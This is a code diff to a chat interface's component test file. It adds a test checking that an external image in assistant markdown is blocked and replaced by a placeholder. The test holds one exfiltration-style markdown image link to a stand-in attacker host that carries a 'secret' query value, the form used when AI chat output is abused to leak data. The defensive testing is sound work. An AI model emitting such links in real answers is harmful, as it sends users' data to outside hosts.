@@ -32,7 +32,7 @@ import {
   resetCapturedMessageItemProps,
 } from './conversation-message-item-mocks';
 
-vi.mock('@epam/ai-dial-chat-hooks', async (importOriginal) =>
+vi.mock('@epam/ai-dial-chat-hooks/attachments', async (importOriginal) =>
   (await import('./conversation-message-item-mocks')).mockChatHooks(
     importOriginal,
   ),
@@ -364,6 +364,23 @@ describe('ConversationMessageItem', () => {
       ).toBe(
         '/api/v1/files/download?bucket=9gRuhxHb&path=appdata%2Fapplications%2Fpublic%2Fdemo%2Fchart.png',
       );
+    });
+
+    it('replaces an external image in assistant markdown with the blocked placeholder', () => {
+      render(
+        <ConversationMessageItem
+          {...defaultProps}
+          msg={{
+            role: MessageRole.Assistant,
+            content: '![leak](https://attacker.example/x.png?d=secret)',
+            timestamp: '2024-01-01T00:00:02Z',
+          }}
+          index={1}
+        />,
+      );
+
+      expect(screen.queryByRole('img', { name: 'leak' })).toBeNull();
+      expect(screen.getByText('External image blocked: leak')).toBeTruthy();
     });
   });
 
